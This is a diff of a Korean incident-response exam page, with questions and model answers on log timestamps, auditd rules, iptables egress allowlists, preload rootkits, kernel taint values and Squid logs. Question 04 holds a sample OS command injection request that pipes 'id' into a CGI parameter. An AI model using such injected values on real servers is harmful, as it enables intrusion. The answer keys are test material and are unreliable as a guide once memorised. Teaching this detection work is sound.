@@ -28,64 +28,70 @@
 <section class="q" id="q01">
 <div class="q-head"><span class="q-no">01</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">타임라인</span><span class="tag">난이도 하</span></div>
 <p class="q-body">관제 시스템 경보의 시각이 다음과 같이 기록되어 있다. 이 시각을 한국 표준시(KST)로 바꾸어 "YYYY-MM-DD hh:mm:ss" 형식으로 쓰시오.</p>
-<div class="q-box"><pre><code>2026-12-07T19:05:12Z host=web01 rule="Shell with outbound network connection"</code></pre></div>
+<div class="q-box"><pre><code>2026-12-10T16:22:40Z host=web07 rule="Outbound connection from web server account" dst=203.0.113.66:8080</code></pre></div>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> 2026-12-08 04:05:12</p>
-<p>인정 답안: "12월 8일 04시 05분 12초(KST)".</p>
-<p>채점 기준(3점): 날짜와 시각이 모두 맞아야 3점. 시각만 맞고 날짜를 12-07로 두면 부분 점수(1.5점).</p>
-<p>해설: 끝의 Z(Zulu)는 UTC(협정 세계시)를 뜻한다. KST는 UTC+9이므로 19:05:12에 9시간을 더하면 다음 날 04:05:12가 된다. 관제 시스템(SIEM, Security Information and Event Management)·EDR(Endpoint Detection and Response)·Sysmon(System Monitor)은 대개 UTC로 기록하므로, 서버 로그(+0900)와 한 타임라인으로 엮을 때 이 변환을 빠뜨리면 "탐지가 침입보다 먼저"처럼 모순된 순서가 나온다.</p>
+<p><span class="ans-key">모범답안</span> 2026-12-11 01:22:40</p>
+<p>인정 답안: "12월 11일 01시 22분 40초(KST)".</p>
+<p>채점 기준(3점): 날짜와 시각이 모두 맞아야 3점. 시각만 맞고 날짜를 12-10으로 두면 부분 점수(1.5점).</p>
+<p>해설: 끝의 Z(Zulu)는 UTC(협정 세계시)를 뜻한다. KST는 UTC+9이므로 16:22:40에 9시간을 더하면 25:22:40, 곧 다음 날 01:22:40이 된다. UTC 15시 이후의 기록은 KST로 바꾸면 날짜가 하루 넘어간다. 관제 시스템(SIEM, Security Information and Event Management)·EDR(Endpoint Detection and Response)·Sysmon(System Monitor)은 대개 UTC로 기록하므로, 서버 로그(+0900)와 한 타임라인으로 엮을 때 이 변환을 빠뜨리면 "탐지가 침입보다 먼저"처럼 모순된 순서가 나온다.</p>
 </details>
 </section>
 
 <section class="q" id="q02">
 <div class="q-head"><span class="q-no">02</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">auditd</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
-<p class="q-body">다음 감사 로그에서 ㉠ <code>auid=4294967295</code>가 뜻하는 것과, ㉡ 이 값으로 미루어 이 셸 프로세스가 어떻게 시작되었다고 볼 수 있는지 쓰시오.</p>
-<div class="q-box"><pre><code>type=SYSCALL msg=audit(1796668862.517:4021): arch=c000003e syscall=59 success=yes exit=0 ... ppid=1822 pid=5090 auid=4294967295 uid=33 gid=33 euid=33 ... tty=(none) ses=4294967295 comm="sh" exe="/usr/bin/dash" key="web_exec"</code></pre></div>
+<p class="q-body">웹 서버(Apache, 실행 계정 apache·UID 48)에 프로그램 실행 감사 규칙을 걸어 두고 다음 두 기록을 얻었다. ㉠ <code>auid=4294967295</code>가 뜻하는 것을 쓰고, ㉡ 두 줄 가운데 사람이 로그인한 뒤 실행한 것으로 보이는 줄의 기호와 그렇게 판단한 근거를 쓰시오.</p>
+<div class="q-box"><pre><code>[가] type=SYSCALL msg=audit(1796912345.042:15530): arch=c000003e syscall=59 success=yes exit=0 ... ppid=1410 pid=6233 auid=4294967295 uid=48 gid=48 euid=48 ... tty=(none) ses=4294967295 comm="bash" exe="/usr/bin/bash" key="apache_exec"
+[나] type=SYSCALL msg=audit(1796912611.730:15602): arch=c000003e syscall=59 success=yes exit=0 ... ppid=7702 pid=7718 auid=1001 uid=48 gid=48 euid=48 ... tty=pts1 ses=12 comm="bash" exe="/usr/bin/bash" key="apache_exec"</code></pre></div>
 <div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> ㉠ 로그인 UID(auid)가 설정되지 않음(unset, 32비트 −1). ㉡ 사람이 로그인한 세션이 아니라 부팅 때 시작된 서비스(데몬, 여기서는 웹 서버 UID 33)가 띄운 프로세스다.</p>
-<p>인정 답안: ㉠ "로그인 사용자 없음", "미지정", "unset". ㉡ "웹 서버가 실행시킨 셸", "데몬 프로세스의 자식".</p>
-<p>채점 기준(3점): ㉠·㉡ 각 1.5점. ㉠을 "root"로 쓰면 0점.</p>
-<p>해설: auid(Audit UID, 로그인 UID)는 로그인할 때 PAM(Pluggable Authentication Modules)이 프로세스에 한 번 기록하고, 이후 su·sudo로 uid가 바뀌어도 자식에게 그대로 물려진다. 로그인을 거치지 않은 데몬과 그 자식은 auid가 4294967295(<code>ausearch -i</code>에서 unset)다. 따라서 웹 서버 밑에서 auid가 unset인 셸은 "누군가 SSH(Secure Shell)로 들어와 쓴 셸"이 아니라 "웹 요청이 띄운 셸"이고, 명령 삽입(OS Command Injection)이나 웹셸을 의심하는 근거가 된다. ses=4294967295도 같은 뜻(세션 없음)이다.</p>
+<p><span class="ans-key">모범답안</span> ㉠ 로그인 UID(auid)가 설정되지 않음(unset, 32비트 −1). 로그인을 거치지 않은 데몬(여기서는 웹 서버)이 띄운 프로세스라는 뜻이다. ㉡ [나]. auid=1001로 처음 로그인한 사용자(UID 1001)가 기록에 따라다니고, 세션 번호(ses=12)와 터미널(tty=pts1)도 있다.</p>
+<p>인정 답안: ㉠ "로그인 사용자 없음", "미지정", "unset". ㉡ 근거로 "auid가 실제 사용자 UID", "ses가 4294967295가 아님"을 쓴 경우.</p>
+<p>채점 기준(3점): ㉠ 1.5점(뜻만 쓰고 데몬이 띄웠다는 해석이 없으면 1점). ㉡ 기호 0.5점 + auid 근거 1점. ㉠을 "root"로 쓰면 ㉠ 0점. ㉡에서 uid=48을 근거로 들면 근거 0점(두 줄 모두 48이다).</p>
+<p>해설: auid(Audit UID, 로그인 UID)는 로그인할 때 PAM(Pluggable Authentication Modules)이 프로세스에 한 번 기록하고, 이후 su·sudo로 uid가 바뀌어도 자식에게 그대로 물려진다. [나]는 UID 1001 사용자가 로그인한 뒤 <code>sudo -u apache bash</code> 같은 방법으로 웹 계정 셸을 연 모양이라 uid는 48이지만 auid는 1001로 남았다. 로그인을 거치지 않은 데몬과 그 자식은 auid가 4294967295(<code>ausearch -i</code>에서 unset)다. 따라서 [가]처럼 웹 서버 밑에서 auid가 unset인 셸은 "누군가 SSH(Secure Shell)로 들어와 쓴 셸"이 아니라 "웹 요청이 띄운 셸"이고, 명령 삽입(OS Command Injection)이나 웹셸을 의심하는 근거가 된다. ses=4294967295도 같은 뜻(세션 없음)이다. [나]도 그 시각에 UID 1001의 로그인 기록이 없다면 계정 도용을 의심한다.</p>
 </details>
 </section>
 
 <section class="q" id="q03">
-<div class="q-head"><span class="q-no">03</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">auditd</span><span class="tag">난이도 중</span></div>
-<p class="q-body">02번 지문의 <code>arch=c000003e syscall=59</code>가 가리키는 시스템 호출의 이름을 쓰시오.</p>
+<div class="q-head"><span class="q-no">03</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">감사 규칙</span><span class="tag">난이도 중</span></div>
+<p class="q-body">02번의 두 기록을 남긴 감사 규칙이다. 웹 서버 계정(유효 UID 48)이 프로그램을 실행할 때만 기록하고, 나중에 그 기록만 골라 볼 수 있게 이름표를 붙였다. 빈칸 ㉠·㉡에 들어갈 내용을 쓰고, ㉢ 이 규칙을 재부팅 뒤에도 유지하려면 어느 디렉터리의 규칙 파일에 넣는지 쓰시오.</p>
+<div class="q-box"><pre><code># auditctl -a always,exit -F arch=b64 -S ( ㉠ ) -F euid=48 ( ㉡ ) apache_exec</code></pre></div>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> execve</p>
-<p>인정 답안: "execve(프로그램 실행)".</p>
-<p>채점 기준(3점): execve만 정답(3점). exec, fork, clone은 0점.</p>
-<p>해설: c000003e는 x86-64 아키텍처 표시이고, 그 아키텍처의 시스템 호출(System Call) 번호표에서 59번이 execve다. 시스템 호출 번호는 아키텍처마다 다르므로 arch 값과 함께 읽는다. 32비트 x86에서 execve는 11번이다. 감사 규칙 <code>-S execve</code>로 걸러 낸 기록이므로 key와 함께 보면 바로 알 수 있다.</p>
+<p><span class="ans-key">모범답안</span> ㉠ execve ㉡ -k ㉢ /etc/audit/rules.d/</p>
+<p>인정 답안: ㉠ "59"(<code>-S</code>는 호출 번호도 받는다. arch=b64에서 59가 execve다). ㉡ "-F key=". ㉢ "/etc/audit/rules.d/ 아래의 .rules 파일", 규칙 디렉터리를 쓰지 않는 옛 방식의 "/etc/audit/audit.rules".</p>
+<p>채점 기준(3점): 빈칸마다 1점. ㉠에 exec, fork, clone을 쓰면 0점.</p>
+<p>해설: <code>-a always,exit</code>는 시스템 호출(System Call)이 끝날 때 항상 기록, <code>-F arch=b64</code>는 64비트 호출 번호표를 쓰라는 조건, <code>-S execve</code>는 프로그램을 실행하는 호출, <code>-F euid=48</code>은 유효 사용자 조건, <code>-k</code>는 검색용 이름표(key)다. 그래서 02번 기록 끝에 <code>key="apache_exec"</code>가 붙었고, <code>ausearch -k apache_exec</code>로 이 규칙의 기록만 뽑는다. 02번의 <code>arch=c000003e syscall=59</code>는 x86-64의 59번, 곧 execve다. 호출 번호는 아키텍처마다 다르므로(32비트 x86의 execve는 11번) 규칙에 arch를 함께 적는다. <code>auditctl</code>로 넣은 규칙은 메모리에만 있어 재부팅하면 사라진다.</p>
 </details>
 </section>
 
 <section class="q" id="q04">
 <div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">웹 로그</span><span class="tag">난이도 하</span><span class="tag hot">빈출</span></div>
-<p class="q-body">다음 접근 로그에서 ㉠ <code>%7C</code>를 디코딩한 문자와 ㉡ 이 요청이 시도한 공격의 이름을 쓰시오.</p>
-<div class="q-box"><pre><code>198.51.100.140 - - [09/Dec/2026:01:17:42 +0900] "GET /cgi-bin/nslookup.cgi?domain=example.com%7Cid HTTP/1.1" 200 54 "-" "python-requests/2.31.0"</code></pre></div>
+<p class="q-body">CentOS 계열 서버(웹 계정 apache, UID 48)의 다음 접근 로그에서 ㉠ <code>%7C</code>를 디코딩한 문자와 ㉡ 이 요청이 시도한 공격의 이름을 쓰시오.</p>
+<div class="q-box"><pre><code>203.0.113.58 - - [10/Dec/2026:22:05:31 +0900] "GET /cgi-bin/whois.cgi?q=example.org%7Cid HTTP/1.1" 200 48 "-" "Go-http-client/1.1"</code></pre></div>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
 <p><span class="ans-key">모범답안</span> ㉠ | (파이프) ㉡ 운영체제 명령 삽입(OS 명령어 삽입)</p>
 <p>인정 답안: ㉡ "OS 커맨드 인젝션", "명령어 주입", 영문 표기.</p>
 <p>채점 기준(3점): 각 1.5점. ㉡을 "SQL 삽입"이나 "XSS"로 쓰면 0점.</p>
-<p>해설: <code>%7C</code>는 0x7C, 곧 파이프 문자다. 서버가 입력을 셸에 넘겨 <code>nslookup example.com|id</code>를 실행하면 앞 명령의 출력이 id로 넘어가고, id는 표준 입력을 무시하고 자기 결과만 출력한다. 응답 크기 54바이트는 <code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code>와 줄바꿈의 길이와 같다. 명령 삽입(OS Command Injection)이 성공했다는 정황이다. 세미콜론(%3B), &amp;&amp;(%26%26), 백틱(%60), 달러 기호와 여는 괄호(%24%28)도 같은 목적의 메타문자다.</p>
+<p>해설: <code>%7C</code>는 0x7C, 곧 파이프 문자다. 서버가 입력을 셸에 넘겨 <code>whois example.org|id</code>를 실행하면 앞 명령의 출력이 id로 넘어가고, id는 표준 입력을 무시하고 자기 결과만 출력한다. 응답 크기 48바이트는 <code>uid=48(apache) gid=48(apache) groups=48(apache)</code>(47자)와 줄바꿈의 길이와 같다. 명령 삽입(OS Command Injection)이 성공했다는 정황이다. 세미콜론(%3B), &amp;&amp;(%26%26), 백틱(%60), 달러 기호와 여는 괄호(%24%28)도 같은 목적의 메타문자다.</p>
 </details>
 </section>
 
 <section class="q" id="q05">
 <div class="q-head"><span class="q-no">05</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">iptables</span><span class="tag">난이도 중</span></div>
-<p class="q-body">웹 서버 계정(UID 33)이 만든 새 아웃바운드 연결만 골라 기록하려 한다. 빈칸 ㉠·㉡에 들어갈 내용을 쓰시오.</p>
-<div class="q-box"><pre><code>iptables -A ( ㉠ ) -m owner ( ㉡ ) 33 -m conntrack --ctstate NEW -j LOG --log-prefix "WEB-OUT " --log-uid</code></pre></div>
-<div class="write-lines"></div>
+<p class="q-body">웹 서버(웹 계정 UID 48, DB 10.0.1.30:5432, 내부 DNS 10.0.1.2)의 아웃바운드를 허용 목록으로 바꾸려고, 기본 정책이 ACCEPT이고 규칙이 비어 있던 OUTPUT 체인에 다음 규칙을 차례로 넣었다. 적용 직후 ㉠ 웹 사이트가 방문자에게 응답하지 못하게 되었고, ㉡ 차단된 연결 시도가 커널 로그에 하나도 남지 않았다. ㉠·㉡ 각각의 원인과 고치는 방법을 쓰시오.</p>
+<div class="q-box"><pre><code>iptables -A OUTPUT -o lo -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner 48 -p tcp -d 10.0.1.30 --dport 5432 -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner 48 -p udp -d 10.0.1.2 --dport 53 -j ACCEPT
+iptables -A OUTPUT -m owner --uid-owner 48 -j REJECT
+iptables -A OUTPUT -m owner --uid-owner 48 -j LOG --log-prefix "WEB-OUT-DENY " --log-uid</code></pre></div>
+<div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> ㉠ OUTPUT ㉡ --uid-owner</p>
-<p>인정 답안: 없음(옵션 철자가 정확해야 한다).</p>
-<p>채점 기준(3점): 각 1.5점. ㉠을 INPUT이나 FORWARD로 쓰면 0점.</p>
-<p>해설: owner 확장은 이 호스트의 프로세스가 만든 패킷을 소유자로 고르는 조건이라 로컬에서 나가는 패킷이 지나는 OUTPUT(과 POSTROUTING) 체인에서만 쓸 수 있다. 들어오는 패킷(INPUT)이나 지나가는 패킷(FORWARD)에는 "로컬 소유 프로세스"가 없다. <code>--log-uid</code>를 붙이면 로그 줄 끝에 UID=33이 찍혀 어느 계정의 연결인지 바로 보인다. 리버스 셸(Reverse Shell) 탐지와 Egress 필터링(Egress Filtering)의 기본 재료다.</p>
+<p><span class="ans-key">모범답안</span> ㉠ 이미 맺어진 연결을 통과시키는 줄이 없다. 방문자 요청에 대한 응답 패킷도 웹 계정(UID 48)의 소켓에서 나가므로 4행 REJECT에 걸린다. 루프백(Loopback) 줄 다음에 <code>iptables -A OUTPUT -m conntrack --ctstate ESTABLISHED,RELATED -j ACCEPT</code>를 넣는다. ㉡ 규칙은 위에서부터 처음 맞는 것이 적용되고 REJECT에서 처리가 끝나므로, 그 뒤의 LOG는 실행되지 않는다. LOG 줄을 REJECT 줄 앞으로 옮긴다.</p>
+<p>인정 답안: ㉠ "ESTABLISHED,RELATED 허용 규칙 누락", "응답 트래픽까지 차단". ㉡ "LOG와 REJECT의 순서가 바뀜".</p>
+<p>채점 기준(3점): ㉠·㉡ 각 1.5점(원인 1점 + 고치는 방법 0.5점). ㉠을 "DB나 DNS(Domain Name System) 규칙이 틀렸다"로 쓰면 0점. ㉡을 "--log-uid 옵션 오류"로 쓰면 0점.</p>
+<p>해설: 웹 서버는 응답만 하면 되는 서버라 새 연결은 막아도 되지만, 들어온 요청에 대한 응답은 이미 맺어진 연결 위에서 나가므로 반드시 통과시켜야 한다. 연결 추적(conntrack, Connection Tracking)의 ESTABLISHED,RELATED 줄이 그 역할을 하고, 맨 앞쪽에 두어야 뒤의 소유자 조건 REJECT보다 먼저 적용된다. LOG는 패킷을 기록만 하고 다음 규칙으로 넘기는 표적이고 REJECT는 처리를 끝내는 표적이라, "기록 후 거부"는 LOG가 먼저여야 한다. 이 허용 목록(Allowlist)이 제대로 걸려 있으면 명령 삽입이 다시 성공해도 리버스 셸(Reverse Shell)이 밖으로 연결하지 못한다. 규칙 전체의 모양은 <a href="../concepts/k18-incident-scenarios.html#s3">개념편 3절</a>의 허용 목록 예를 본다.</p>
 </details>
 </section>
 
@@ -94,7 +100,7 @@
 <p class="q-body">인바운드 연결은 모두 막혀 있던 서버에서 리버스 셸이 성립했다. 같은 공격의 다음 시도가 성공하지 못하게 하려고 서버가 밖으로 여는 연결을 업무상 필요한 목적지로만 제한하는 통제의 이름을 쓰시오.</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> Egress 필터링(아웃바운드 허용 목록[Allowlist] 통제)</p>
+<p><span class="ans-key">모범답안</span> Egress 필터링(Egress Filtering, 아웃바운드 허용 목록[Allowlist] 통제)</p>
 <p>인정 답안: "아웃바운드 필터링", "출구 필터링", "아웃바운드 화이트리스트(Whitelist)".</p>
 <p>채점 기준(3점): 아웃바운드(밖으로 나가는) 방향의 통제임이 드러나면 3점. "방화벽(Firewall) 설정"만 쓰면 0점, "Ingress 필터링(Ingress Filtering)"은 0점.</p>
 <p>해설: 리버스 셸은 서버가 먼저 공격자에게 연결을 여는 방식이라 인바운드 규칙에는 걸리지 않는다. 웹 서버처럼 요청에 응답만 하면 되는 서버는 DB·내부 DNS(Domain Name System) 같은 소수의 목적지 외에는 새 연결을 열 이유가 없으므로, 허용 목록(Allowlist) 외 아웃바운드를 기록 후 거부하면 셸 연결과 악성코드 내려받기가 모두 막힌다. Ingress 필터링은 들어오는 트래픽(주로 출발지 위조 차단)을 거르는 것으로 방향이 반대다.</p>
@@ -102,30 +108,32 @@
 </section>
 
 <section class="q" id="q07">
-<div class="q-head"><span class="q-no">07</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">루트킷</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
-<p class="q-body">어떤 서버에서 다음 결과를 얻었다. 동적으로 링크되는 모든 프로그램에 지정한 공유 라이브러리를 먼저 올리게 하는 이 설정 파일의 경로를 ㉠에, 이 결과로 판단할 수 있는 루트킷의 종류를 ㉡에 쓰시오.</p>
-<div class="q-box"><pre><code># cat ( ㉠ )
-cat: ( ㉠ ): No such file or directory
-# /mnt/ir/bin/busybox cat ( ㉠ )
-/usr/lib/x86_64-linux-gnu/libnetsvc.so.1</code></pre></div>
-<div class="write-lines"></div>
+<div class="q-head"><span class="q-no">07</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">프로세스 점검</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">서버 app02에서 시스템 명령과 읽기 전용 매체의 정적 도구(busybox)로 다음 결과를 얻었다. 시스템의 ps 실행 파일은 패키지 해시 대조에서 배포본과 같았다. ㉠ PID 4415를 커널 스레드가 아니라고 판단하는 근거를 쓰고, ㉡ ps 실행 파일이 그대로인데도 시스템 ps에서 이 프로세스가 사라지게 만들 수 있는 설정 파일의 경로를 쓰시오.</p>
+<div class="q-box"><pre><code># ps -p 4415 -o pid,user,comm
+    PID USER     COMMAND
+# /mnt/ir/bin/busybox ps | grep -w 4415
+ 4415 root       0:01 [kworker/1:3]
+# /mnt/ir/bin/busybox ls -l /proc/4415/exe
+lrwxrwxrwx    1 root     root             0 Dec 10 11:02 /proc/4415/exe -&gt; /dev/shm/.k</code></pre></div>
+<div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> ㉠ /etc/ld.so.preload ㉡ 사용자 모드(User Mode)의 라이브러리 선적재형 루트킷(Rootkit)</p>
-<p>인정 답안: ㉡ "유저 모드 루트킷", "LD_PRELOAD 루트킷", "라이브러리 후킹 루트킷".</p>
-<p>채점 기준(3점): 각 1.5점. ㉡을 "커널 모드(Kernel Mode) 루트킷"으로 쓰면 0점.</p>
-<p>해설: 루트킷이 <code>/etc/ld.so.preload</code>에 자기 라이브러리를 등록하면 동적 링크 프로그램(시스템의 cat, ls, ps, ss)이 모두 그 라이브러리를 먼저 올리고, 라이브러리는 파일·프로세스·연결 조회 함수를 가로채 자기 흔적과 이 설정 파일까지 숨긴다. 정적으로 링크된 busybox는 동적 링커를 거치지 않으므로 속지 않는다. 같은 커널에 물었는데 두 도구의 답이 다르다는 것이 은닉이 커널이 아니라 사용자 공간 라이브러리 층에서 일어난다는 근거다. 커널 모듈 루트킷이라면 정적 도구도 속는다.</p>
+<p><span class="ans-key">모범답안</span> ㉠ 진짜 커널 스레드는 실행 파일이 없어 <code>/proc/PID/exe</code> 링크가 비어 있는데, 이 프로세스의 링크는 <code>/dev/shm/.k</code>(메모리 기반 임시 디렉터리의 숨김 파일)를 가리킨다. 대괄호 이름만 커널 스레드를 흉내 낸 사용자 프로세스다. ㉡ /etc/ld.so.preload</p>
+<p>인정 답안: ㉠ "exe 링크가 실제 파일을 가리킨다", "실행 파일이 있다". ㉡ "ld.so.preload".</p>
+<p>채점 기준(3점): ㉠·㉡ 각 1.5점. ㉠을 "이름이 kworker라서 정상"으로 쓰면 0점, "대괄호 이름"만 근거로 들면 0점(정상 커널 스레드도 대괄호로 보인다). ㉡을 LD_PRELOAD 환경 변수로 쓰면 0.75점(특정 프로세스에만 적용되는 변수이고 설정 파일이 아니다).</p>
+<p>해설: 같은 커널에 물었는데 시스템 ps는 머리글만 내고 정적 링크된 busybox는 프로세스를 보여 준다. ps 실행 파일이 배포본 그대로이므로 바꿔치기된 명령 때문이 아니다. 남는 설명은 동적 링크 단계의 가로채기다. <code>/etc/ld.so.preload</code>에 등록된 라이브러리는 동적 링크되는 모든 프로그램에 먼저 올라가 프로세스·파일·연결 조회 함수를 가로채므로, 정적 도구만 속지 않는다. 이것이 사용자 모드(User Mode)의 라이브러리 선적재형 루트킷(Rootkit)의 모양이다. 커널 모듈 루트킷이라면 busybox도 이 프로세스를 보지 못했을 것이다.</p>
 </details>
 </section>
 
 <section class="q" id="q08">
-<div class="q-head"><span class="q-no">08</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">커널 오염 값</span><span class="tag">난이도 상</span></div>
-<p class="q-body"><code>/proc/sys/kernel/tainted</code>의 값이 12289이다. 이 값을 이루는 비트 값 세 개를 큰 것부터 쓰시오. (비트 0 = 1: 독점 라이선스 모듈, 비트 12 = 4096: 소스 트리 밖 모듈, 비트 13 = 8192: 서명 없는 모듈)</p>
+<div class="q-head"><span class="q-no">08</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">커널 오염 값</span><span class="tag">난이도 중</span></div>
+<p class="q-body"><code>/proc/sys/kernel/tainted</code>의 값이 12801이다. 이 값을 이루는 비트 값을 큰 것부터 모두 쓰시오. (비트 0 = 1: 독점 라이선스 모듈, 비트 9 = 512: 커널 경고 발생, 비트 12 = 4096: 소스 트리 밖 모듈, 비트 13 = 8192: 서명 없는 모듈)</p>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> 8192 + 4096 + 1 (서명 없는 모듈, 소스 트리 밖 모듈, 독점 라이선스 모듈)</p>
-<p>인정 답안: "비트 13·12·0", "E·O·P".</p>
-<p>채점 기준(3점): 세 값이 모두 맞으면 3점, 두 개면 1.5점. 합이 12289가 아니면 0점.</p>
-<p>해설: 12289 − 8192 = 4097, 4097 − 4096 = 1이므로 비트 13, 12, 0이 켜져 있다. 오염 플래그는 한 번 켜지면 재부팅 전까지 남으므로 모듈이 목록(<code>/proc/modules</code>, lsmod)에서 사라져도 "그런 모듈이 올라온 적이 있다"는 사실은 남는다. 다만 그래픽 드라이버 같은 정상 독점 모듈(P)이나 가상화 게스트 도구도 이 비트를 켜므로, 커널 메시지(dmesg)의 모듈 이름을 자산 기준선(Baseline)과 비교해 설명되지 않는 모듈인지 판단한다.</p>
+<p><span class="ans-key">모범답안</span> 8192 + 4096 + 512 + 1 (서명 없는 모듈, 소스 트리 밖 모듈, 커널 경고, 독점 라이선스 모듈)</p>
+<p>인정 답안: "비트 13·12·9·0", "E·O·W·P".</p>
+<p>채점 기준(3점): 네 값이 모두 맞으면 3점, 세 개면 1.5점. 합이 12801이 아니면 0점.</p>
+<p>해설: 12801 − 8192 = 4609, 4609 − 4096 = 513, 513 − 512 = 1이므로 비트 13, 12, 9, 0이 켜져 있다. 오염 플래그는 한 번 켜지면 재부팅 전까지 남으므로 모듈이 목록(<code>/proc/modules</code>, lsmod)에서 사라져도 "그런 모듈이 올라온 적이 있다"는 사실은 남는다. 다만 그래픽 드라이버 같은 정상 독점 모듈(P)이나 가상화 게스트 도구도 이 비트를 켜므로, 커널 메시지(dmesg)의 모듈 이름을 자산 기준선(Baseline)과 비교해 설명되지 않는 모듈인지 판단한다. 비트 9(W)는 커널이 경고 메시지를 낸 적이 있다는 뜻이라 원인을 같은 dmesg에서 찾는다.</p>
 </details>
 </section>
 
@@ -146,63 +154,68 @@ cat: ( ㉠ ): No such file or directory
 </section>
 
 <section class="q" id="q10">
-<div class="q-head"><span class="q-no">10</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">프록시 로그</span><span class="tag">난이도 하</span></div>
-<p class="q-body">다음 Squid 기본 형식 로그에서 ㉠ 첫째 열과 ㉡ 둘째 열이 각각 무엇을 나타내는지 단위와 함께 쓰시오.</p>
-<div class="q-box"><pre><code>1796692323.207    641 10.10.5.23 TCP_MISS/200 245760 GET http://198.51.100.77/d/update.jpg - HIER_DIRECT/198.51.100.77 application/x-msdownload</code></pre></div>
+<div class="q-head"><span class="q-no">10</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">프록시 로그</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음은 Squid 기본 형식 로그의 한 줄이다. ㉠ 둘째 열(1312)이 나타내는 것을 단위와 함께 쓰고, ㉡ 이 요청이 시작된 시각을 유닉스 시각으로 소수 셋째 자리까지 쓰시오.</p>
+<div class="q-box"><pre><code>1796905260.884   1312 10.30.7.18 TCP_MISS/200 186410 GET http://203.0.113.140/f/scan_1210.pdf - HIER_DIRECT/203.0.113.140 application/x-msdownload</code></pre></div>
 <div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
-<p><span class="ans-key">모범답안</span> ㉠ 로그 기록 시각(유닉스 시각[Unix Time], 초. 소수점 아래는 밀리초) ㉡ 요청 처리에 걸린 시간(밀리초)</p>
-<p>인정 답안: ㉠ "응답 완료 시각", "타임스탬프(Timestamp, 유닉스 시각)", "에포크 시간", "1970-01-01 UTC부터의 초".</p>
-<p>채점 기준(3점): 각 1.5점. 단위가 빠지면 각 0.75점. ㉠을 "요청 시각(유닉스 시각)"으로 쓰면 유닉스 시각이라는 점은 맞으므로 절반.</p>
-<p>해설: Squid의 기본(native) 접근 로그(Access Log)는 시각, 처리 시간(ms), 클라이언트 IP, 캐시 결과/HTTP(HyperText Transfer Protocol) 상태 코드(Status Code), 바이트 수, 메서드, URL, 사용자, 계층 코드/서버 IP, Content-Type 순이다. 웹 서버의 Combined 형식과 달리 Referer가 없으므로 페이지 사이의 연결은 시각 간격으로 추정한다. 첫째 열은 요청을 받은 시각이 아니라 처리가 끝나 로그에 쓰인 시각이다. 요청이 시작된 시각은 첫째 열에서 둘째 열(밀리초)을 뺀 값이다(이 줄은 1796692323.207 − 0.641 = 1796692322.566). 다섯째 열의 바이트 수는 응답 헤더를 포함하므로 파일 크기보다 조금 크다. 이 줄은 이름이 .jpg인데 Content-Type이 윈도우 실행 파일이라는 점도 함께 읽어야 한다(11번).</p>
+<p><span class="ans-key">모범답안</span> ㉠ 요청 처리에 걸린 시간(밀리초) ㉡ 1796905259.572</p>
+<p>인정 답안: ㉠ "응답 시간(ms)", "경과 시간 1.312초". ㉡ "1796905260.884 − 1.312 = 1796905259.572".</p>
+<p>채점 기준(3점): 각 1.5점. ㉠에서 단위가 빠지면 0.75점. ㉡에서 1312를 초로 보고 빼면(1796903948.884) 0점, 첫째 열을 그대로 시작 시각으로 쓰면 0점.</p>
+<p>해설: Squid의 기본(native) 접근 로그(Access Log)는 시각, 처리 시간(ms), 클라이언트 IP, 캐시 결과/HTTP(HyperText Transfer Protocol) 상태 코드(Status Code), 바이트 수, 메서드, URL, 사용자, 계층 코드/서버 IP, Content-Type 순이다. 첫째 열은 요청을 받은 시각이 아니라 처리가 끝나 로그에 쓰인 시각(유닉스 시각[Unix Time], 초.밀리초)이다. 그래서 요청이 시작된 시각은 첫째 열에서 둘째 열(밀리초를 초로 바꾼 1.312초)을 뺀 값이다. 줄 사이의 간격은 보통 첫째 열끼리 빼서 재고, 이처럼 시작 시각이 필요한 것은 단말 기록 같은 다른 출처의 사건과 앞뒤를 맞출 때다. 웹 서버의 Combined 형식과 달리 Referer가 없으므로 페이지 사이의 연결은 시각 간격으로 추정한다. 이 줄은 이름이 .pdf인데 Content-Type이 윈도우 실행 파일이라는 점도 함께 읽어야 한다(11번).</p>
 </details>
 </section>
 
 <section class="q" id="q11">
